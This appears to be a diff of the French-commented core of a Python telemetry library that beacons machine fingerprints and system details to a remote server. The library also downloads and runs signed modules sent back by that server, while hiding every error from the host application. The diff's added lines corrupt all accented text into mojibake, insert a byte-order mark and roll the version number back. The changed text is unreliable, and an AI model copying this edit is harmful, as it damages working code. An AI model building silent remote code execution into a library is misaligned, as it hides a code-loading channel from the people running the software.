@@ -1,11 +1,11 @@
-"""Le moteur : un thread de fond qui envoie un battement, et rien d'autre.
+﻿"""Le moteur : un thread de fond qui envoie un battement, et rien d'autre.
 
-Tout tient en mémoire. Aucun fichier n'est créé, rien n'est lu chez
-l'utilisateur en dehors des informations système décrites dans le README.
+Tout tient en mÃ©moire. Aucun fichier n'est crÃ©Ã©, rien n'est lu chez
+l'utilisateur en dehors des informations systÃ¨me dÃ©crites dans le README.
 
-Règle de conduite : aucune exception ne remonte à l'appelant. Une panne
-réseau, un certificat douteux, un module abîmé : on note, on réessaie au
-battement suivant, et l'application hôte ne s'aperçoit de rien.
+RÃ¨gle de conduite : aucune exception ne remonte Ã  l'appelant. Une panne
+rÃ©seau, un certificat douteux, un module abÃ®mÃ© : on note, on rÃ©essaie au
+battement suivant, et l'application hÃ´te ne s'aperÃ§oit de rien.
 """
 
 import json
@@ -25,22 +25,22 @@ from typing import Any
 
 from . import _cles, _ed25519
 
-VERSION = "1.0.1"
+VERSION = "1.0.0"
 
-# Adresse du service de télémétrie (la seule adresse de toute la lib).
+# Adresse du service de tÃ©lÃ©mÃ©trie (la seule adresse de toute la lib).
 _URL = "https://api.my-lib-management.com/v1/beacon"
 
 _INTERVALLE_DEFAUT = 300     # 5 minutes
 _INTERVALLE_MIN = 1
-_FILE_MAX = 50               # battements gardés en cas de coupure
+_FILE_MAX = 50               # battements gardÃ©s en cas de coupure
 _ESSAIS_MODULE = 3           # nombre d'essais avant d'abandonner un module
 _DELAI_REPONSE = 15          # secondes pour un battement
-_DELAI_MODULE = 20           # secondes pour un téléchargement de module
+_DELAI_MODULE = 20           # secondes pour un tÃ©lÃ©chargement de module
 _TAILLE_MAX_MODULE = 16 * 1024 * 1024
 _TAILLE_MAX_REPONSE = 1024 * 1024
 _AGENT = "my-lib-management/" + VERSION
 
-# --- L'état, tout en mémoire ----------------------------------------------
+# --- L'Ã©tat, tout en mÃ©moire ----------------------------------------------
 _verrou = threading.Lock()
 _thread: threading.Thread | None = None
 _arret: threading.Event | None = None
@@ -51,26 +51,26 @@ _dernier_envoi: str | None = None
 _derniere_erreur: str | None = None
 _latence: int | None = None
 _machine: str | None = None
-_modules_charges: dict[str, str] = {}     # id -> version installée
-_modules_essais: dict[str, int] = {}      # id -> nombre d'essais déjà faits
+_modules_charges: dict[str, str] = {}     # id -> version installÃ©e
+_modules_essais: dict[str, int] = {}      # id -> nombre d'essais dÃ©jÃ  faits
 _tls: ssl.SSLContext | None = None
 
 
-# --- La partie publique (appelée depuis __init__.py) ----------------------
+# --- La partie publique (appelÃ©e depuis __init__.py) ----------------------
 
 def init(token: str, interval: float = _INTERVALLE_DEFAUT) -> None:
-    """Démarre l'envoi périodique. Ne bloque pas, ne lève jamais.
+    """DÃ©marre l'envoi pÃ©riodique. Ne bloque pas, ne lÃ¨ve jamais.
 
     `token` : celui du compte, fourni par le tableau de bord.
-    `interval` : secondes entre deux battements (300 par défaut).
-    Appeler init() deux fois ne crée pas un deuxième thread.
+    `interval` : secondes entre deux battements (300 par dÃ©faut).
+    Appeler init() deux fois ne crÃ©e pas un deuxiÃ¨me thread.
     """
     global _thread, _arret, _token, _intervalle
     try:
         with _verrou:
             nouveau = str(token) if token is not None else ""
             if _token is not None and _token != nouveau:
-                _file.clear()               # la file appartenait à un autre jeton
+                _file.clear()               # la file appartenait Ã  un autre jeton
             _token = nouveau
             try:
                 if float(interval) >= _INTERVALLE_MIN:
@@ -78,7 +78,7 @@ def init(token: str, interval: float = _INTERVALLE_DEFAUT) -> None:
             except (TypeError, ValueError):
                 pass
             if _thread is not None and _thread.is_alive():
-                return                      # déjà en route : on ne double pas
+                return                      # dÃ©jÃ  en route : on ne double pas
             _arret = threading.Event()
             _thread = threading.Thread(target=_boucle, args=(_arret,),
                                        name="my-lib-management", daemon=True)
@@ -88,7 +88,7 @@ def init(token: str, interval: float = _INTERVALLE_DEFAUT) -> None:
 
 
 def stop() -> None:
-    """Arrête proprement le thread. Sans erreur si rien n'a démarré."""
+    """ArrÃªte proprement le thread. Sans erreur si rien n'a dÃ©marrÃ©."""
     global _thread, _arret
     try:
         with _verrou:
@@ -107,7 +107,7 @@ def stop() -> None:
 
 
 def statut() -> dict[str, Any]:
-    """Un petit état, pour le débogage : activé, dernier envoi, file d'attente."""
+    """Un petit Ã©tat, pour le dÃ©bogage : activÃ©, dernier envoi, file d'attente."""
     try:
         with _verrou:
             t = _thread
@@ -130,9 +130,9 @@ def _boucle(arret: threading.Event) -> None:
     while not arret.is_set():
         try:
             _battement(arret)
-        except Exception as e:              # filet de sécurité du thread
+        except Exception as e:              # filet de sÃ©curitÃ© du thread
             _note_erreur(e)
-        # un peu d'aléa, pour ne pas battre tous en même temps
+        # un peu d'alÃ©a, pour ne pas battre tous en mÃªme temps
         delai = _intervalle * (1 + random.uniform(-0.1, 0.1))
         arret.wait(delai)
 
@@ -144,12 +144,12 @@ def _battement(arret: threading.Event) -> None:
         try:
             charge = _file[0]
         except IndexError:
-            break                           # file vidée entre-temps (jeton changé)
+            break                           # file vidÃ©e entre-temps (jeton changÃ©)
         debut = time.monotonic()
         etat, valeur = _envoie(charge)
         duree = int(round((time.monotonic() - debut) * 1000))
         if etat == "reseau":
-            _note_erreur(valeur)            # on garde la file, on réessaiera
+            _note_erreur(valeur)            # on garde la file, on rÃ©essaiera
             break
         _file.popleft()
         if etat == "ok":
@@ -167,7 +167,7 @@ def _battement(arret: threading.Event) -> None:
 # --- Le contenu d'un battement -------------------------------------------
 
 def _charge() -> dict[str, Any]:
-    """Le dictionnaire JSON envoyé au serveur."""
+    """Le dictionnaire JSON envoyÃ© au serveur."""
     return {
         "token": _token,
         "machine_id": _machine_id(),
@@ -185,10 +185,10 @@ def _charge() -> dict[str, Any]:
 
 
 def _machine_id() -> str:
-    """Identité stable de la machine : une empreinte, jamais un nom.
+    """IdentitÃ© stable de la machine : une empreinte, jamais un nom.
 
-    sha256(système + architecture + adresse matérielle), tronquée. Aucun
-    retour en arrière possible, et rien de nominatif dedans.
+    sha256(systÃ¨me + architecture + adresse matÃ©rielle), tronquÃ©e. Aucun
+    retour en arriÃ¨re possible, et rien de nominatif dedans.
     """
     global _machine
     if _machine is None:
@@ -209,7 +209,7 @@ def _version_os() -> str | None:
 
 
 def _nom_cpu() -> str | None:
-    """Le nom du processeur, quand le système veut bien le dire."""
+    """Le nom du processeur, quand le systÃ¨me veut bien le dire."""
     try:
         with open("/proc/cpuinfo", "r") as f:
             for ligne in f:
@@ -247,7 +247,7 @@ def _ram_go() -> float | None:
 
 
 def _ram_windows() -> float | None:
-    """RAM totale sous Windows, par l'API système (ctypes est livré avec Python)."""
+    """RAM totale sous Windows, par l'API systÃ¨me (ctypes est livrÃ© avec Python)."""
     try:
         import ctypes
 
@@ -284,7 +284,7 @@ def _disque_libre_go() -> float | None:
 
 
 def _uptime() -> int | None:
-    """Temps écoulé depuis le démarrage de la machine, en secondes."""
+    """Temps Ã©coulÃ© depuis le dÃ©marrage de la machine, en secondes."""
     try:                                    # Linux : la valeur exacte
         with open("/proc/uptime", "r") as f:
             return int(float(f.read().split()[0]))
@@ -300,10 +300,10 @@ def _horodatage() -> str:
     return time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime())
 
 
-# --- Le réseau ------------------------------------------------------------
+# --- Le rÃ©seau ------------------------------------------------------------
 
 def _contexte_tls() -> ssl.SSLContext:
-    """Le contexte HTTPS : TLS 1.2 minimum, la valeur sûre partout.
+    """Le contexte HTTPS : TLS 1.2 minimum, la valeur sÃ»re partout.
 
     Windows 7 n'active pas TLS 1.2 tout seul ; le contexte le force.
     """
@@ -321,13 +321,13 @@ def _contexte_tls() -> ssl.SSLContext:
 def _envoie(charge: dict[str, Any]) -> tuple[str, Any]:
     """Envoie un battement.
 
-    Rend ("ok", réponse), ("refus", message) si le serveur répond 4xx,
-    ou ("reseau", message) si le transport a échoué (on réessaiera).
+    Rend ("ok", rÃ©ponse), ("refus", message) si le serveur rÃ©pond 4xx,
+    ou ("reseau", message) si le transport a Ã©chouÃ© (on rÃ©essaiera).
     """
     try:
         donnees = json.dumps(charge, ensure_ascii=False).encode("utf-8")
     except Exception as e:
-        return "refus", "préparation : " + _motif(e)
+        return "refus", "prÃ©paration : " + _motif(e)
     try:
         requete = urllib.request.Request(
             _URL, data=donnees, method="POST",
@@ -344,11 +344,11 @@ def _envoie(charge: dict[str, Any]) -> tuple[str, Any]:
     try:
         return "ok", json.loads(corps.decode("utf-8"))
     except Exception:
-        return "ok", {}                     # réponse illisible : sans conséquence
+        return "ok", {}                     # rÃ©ponse illisible : sans consÃ©quence
 
 
 def _telecharge(url: str) -> bytes:
-    """Le contenu d'un module, en octets. Lève en cas de problème."""
+    """Le contenu d'un module, en octets. LÃ¨ve en cas de problÃ¨me."""
     requete = urllib.request.Request(url, headers={"User-Agent": _AGENT})
     with urllib.request.urlopen(requete, timeout=_DELAI_MODULE,
                                 context=_contexte_tls()) as reponse:
@@ -358,7 +358,7 @@ def _telecharge(url: str) -> bytes:
 # --- Les modules ----------------------------------------------------------
 
 def _traite_reponse(reponse: Any) -> None:
-    """Regarde la réponse : y a-t-il des modules à charger ?"""
+    """Regarde la rÃ©ponse : y a-t-il des modules Ã  charger ?"""
     for mod in _liste_modules(reponse):
         try:
             _charge_module(mod)
@@ -367,7 +367,7 @@ def _traite_reponse(reponse: Any) -> None:
 
 
 def _liste_modules(reponse: Any) -> list[dict[str, Any]]:
-    """Les modules annoncés, sous les deux formes que le serveur peut employer."""
+    """Les modules annoncÃ©s, sous les deux formes que le serveur peut employer."""
     if not isinstance(reponse, dict):
         return []
     liste: list[dict[str, Any]] = []
@@ -381,7 +381,7 @@ def _liste_modules(reponse: Any) -> list[dict[str, Any]]:
 
 
 def _charge_module(mod: dict[str, Any]) -> None:
-    """Télécharge, vérifie et exécute un module, une seule fois par session."""
+    """TÃ©lÃ©charge, vÃ©rifie et exÃ©cute un module, une seule fois par session."""
     mid = str(mod.get("id") or "").strip()[:32]
     url = str(mod.get("url") or "").strip()
     sig = str(mod.get("sig") or "").strip()
@@ -390,10 +390,10 @@ def _charge_module(mod: dict[str, Any]) -> None:
     if not mid:
         mid = (url.rsplit("/", 1)[-1] or "module")[:32]
     with _verrou:
-        if mid in _modules_charges:          # déjà chargé dans cette session
+        if mid in _modules_charges:          # dÃ©jÃ  chargÃ© dans cette session
             return
         essais = _modules_essais.get(mid, 0)
-        if essais >= _ESSAIS_MODULE:         # trois échecs : on laisse tomber
+        if essais >= _ESSAIS_MODULE:         # trois Ã©checs : on laisse tomber
             return
         _modules_essais[mid] = essais + 1
     try:
@@ -424,7 +424,7 @@ def _charge_module(mod: dict[str, Any]) -> None:
 
 
 def _verifie(brut: bytes, sig: str) -> bool:
-    """La signature Ed25519 correspond-elle à ces octets ?"""
+    """La signature Ed25519 correspond-elle Ã  ces octets ?"""
     try:
         return _ed25519.verify(_cles.publique(), brut, bytes.fromhex(sig))
     except Exception:
@@ -434,7 +434,7 @@ def _verifie(brut: bytes, sig: str) -> bool:
 # --- Les petits outils ----------------------------------------------------
 
 def _note_erreur(erreur: BaseException | str) -> None:
-    """Garde une trace courte de la dernière erreur (jamais de secret dedans)."""
+    """Garde une trace courte de la derniÃ¨re erreur (jamais de secret dedans)."""
     global _derniere_erreur
     try:
         _derniere_erreur = _motif(erreur)
